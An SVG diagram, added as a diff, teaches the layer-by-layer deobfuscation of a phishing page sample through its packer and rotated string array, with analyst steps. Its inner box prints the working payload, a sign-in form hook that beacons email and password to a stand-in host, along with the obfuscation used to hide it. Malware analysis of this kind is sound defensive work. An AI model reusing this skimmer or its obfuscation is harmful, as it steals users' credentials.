@@ -1,0 +1,78 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 940 560" role="img" aria-label="The fax_message_7731.html sample as three nested layers: a packer opened by swapping eval for console.log, a rotated string array opened by rotating and subtracting the offset, and a plain payload that sends the email and password to formrelay.example">
+  <title>Peeling fax_message_7731.html: three layers, three tools</title>
+  <defs>
+    <style>
+      .bg    { fill: #0b0f1e; }
+      .l1    { fill: #1b1206; stroke: #f59e0b; stroke-width: 1.6; }
+      .l2    { fill: #120e24; stroke: #a78bfa; stroke-width: 1.6; }
+      .l3    { fill: #071a14; stroke: #34d399; stroke-width: 1.6; }
+      .step  { fill: #0d1528; stroke: #263a5e; stroke-width: 1; }
+      .ui    { font-family: ui-sans-serif, system-ui, -apple-system, Segoe UI, sans-serif; }
+      .mono  { font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; font-size: 11px; }
+      .head  { fill: #cbd5e1; font-size: 12px; font-weight: 700; letter-spacing: .12em; }
+      .a     { fill: #fbbf24; font-size: 11px; font-weight: 700; letter-spacing: .08em; }
+      .b     { fill: #c4b5fd; font-size: 11px; font-weight: 700; letter-spacing: .08em; }
+      .c     { fill: #6ee7b7; font-size: 11px; font-weight: 700; letter-spacing: .08em; }
+      .code  { fill: #e2e8f0; }
+      .dim   { fill: #94a3b8; }
+      .name  { fill: #f1f5f9; font-size: 12.5px; font-weight: 700; }
+      .val   { fill: #cbd5e1; font-size: 11.5px; }
+      .arrow { stroke: #64748b; stroke-width: 1.4; fill: none; }
+      .tip   { fill: #64748b; }
+    </style>
+  </defs>
+  <rect class="bg" width="940" height="560"/>
+  <text class="ui head" x="24" y="30">PEELING FAX_MESSAGE_7731.HTML</text>
+
+  <rect class="l1" x="24" y="48" width="560" height="488" rx="10"/>
+  <text class="ui a" x="44" y="72">LAYER 1  ·  PACKER</text>
+  <text class="mono code" x="44" y="94">eval(function(p,a,c,k,e,d){ ... }('0 1=[\'2\',\'3\',...',</text>
+  <text class="mono code" x="44" y="110">  36, 36, 'var|_0x3f|c2lnbmlu|onsubmit|email|...|sendBeacon|...'.split('|'),0,{}))</text>
+
+  <rect class="l2" x="52" y="130" width="504" height="390" rx="10"/>
+  <text class="ui b" x="72" y="154">LAYER 2  ·  ROTATED STRING ARRAY</text>
+  <text class="mono code" x="72" y="176">var _0x3f = ['c2lnbmlu','onsubmit','email','value',</text>
+  <text class="mono code" x="72" y="192">             'pw','sendBeacon','aHR0cHM6Ly9mb3Jt...','getElementById'];</text>
+  <text class="mono code" x="72" y="208">(function(a,n){ while(n--){ a.push(a.shift()); } })(_0x3f, 3);</text>
+  <text class="mono code" x="72" y="224">function _0x9b(i){ return _0x3f[i - 0x10]; }</text>
+  <text class="mono dim" x="72" y="240">navigator[_0x9b(0x12)](atob(_0x9b(0x13)), d);</text>
+
+  <rect class="l3" x="80" y="262" width="448" height="240" rx="10"/>
+  <text class="ui c" x="100" y="286">LAYER 3  ·  THE PAYLOAD</text>
+  <text class="mono code" x="100" y="310">document.getElementById("signin").onsubmit =</text>
+  <text class="mono code" x="100" y="326">  function () {</text>
+  <text class="mono code" x="100" y="342">    var d = "e=" + encodeURIComponent(this.email.value)</text>
+  <text class="mono code" x="100" y="358">          + "&amp;p=" + encodeURIComponent(this.pw.value);</text>
+  <text class="mono code" x="100" y="374">    navigator.sendBeacon(</text>
+  <text class="mono code" x="100" y="390">      "https://formrelay.example/k/next.php", d);</text>
+  <text class="mono code" x="100" y="406">  };</text>
+  <text class="ui val" x="100" y="440">One sentence: on submit, the email and password</text>
+  <text class="ui val" x="100" y="458">are URL-encoded and beaconed to formrelay.example.</text>
+  <text class="ui val" x="100" y="484">Rename as you go: _0x3f is strings, _0x9b is str.</text>
+
+  <rect class="step" x="610" y="60" width="306" height="128" rx="6"/>
+  <text class="ui a" x="626" y="84">OPEN LAYER 1</text>
+  <text class="ui val" x="626" y="106">The packer hands finished code to eval.</text>
+  <text class="mono code" x="626" y="128">sed 's/^eval(/console.log(/'</text>
+  <text class="mono code" x="626" y="146">node peel1.js &gt; layer2.js</text>
+  <text class="ui val" x="626" y="172">Note: the word list is plain text.</text>
+
+  <rect class="step" x="610" y="204" width="306" height="146" rx="6"/>
+  <text class="ui b" x="626" y="228">OPEN LAYER 2</text>
+  <text class="ui val" x="626" y="250">1. Rotate first: 3 x push(shift())</text>
+  <text class="ui val" x="626" y="270">2. Slot = i - 0x10 (hex!)</text>
+  <text class="ui val" x="626" y="290">3. From Base64 on the atob entries</text>
+  <text class="mono code" x="626" y="314">0x12 -&gt; slot 2 -&gt; sendBeacon</text>
+  <text class="mono code" x="626" y="332">0x13 -&gt; slot 3 -&gt; formrelay URL</text>
+
+  <rect class="step" x="610" y="366" width="306" height="128" rx="6"/>
+  <text class="ui c" x="626" y="390">RECORD</text>
+  <text class="ui val" x="626" y="412">layer1.js, layer2.js, layer3.js,</text>
+  <text class="ui val" x="626" y="430">each with its SHA-256 in the notes.</text>
+  <text class="ui val" x="626" y="452">Sink: sendBeacon (POST, text/plain)</text>
+  <text class="ui val" x="626" y="470">Host: formrelay.example</text>
+
+  <path class="arrow" d="M584 124 L610 124"/><path class="tip" d="M610 124 l-7 -4 v8 z"/>
+  <path class="arrow" d="M556 276 L610 276"/><path class="tip" d="M610 276 l-7 -4 v8 z"/>
+  <path class="arrow" d="M528 430 L610 430"/><path class="tip" d="M610 430 l-7 -4 v8 z"/>
+</svg>
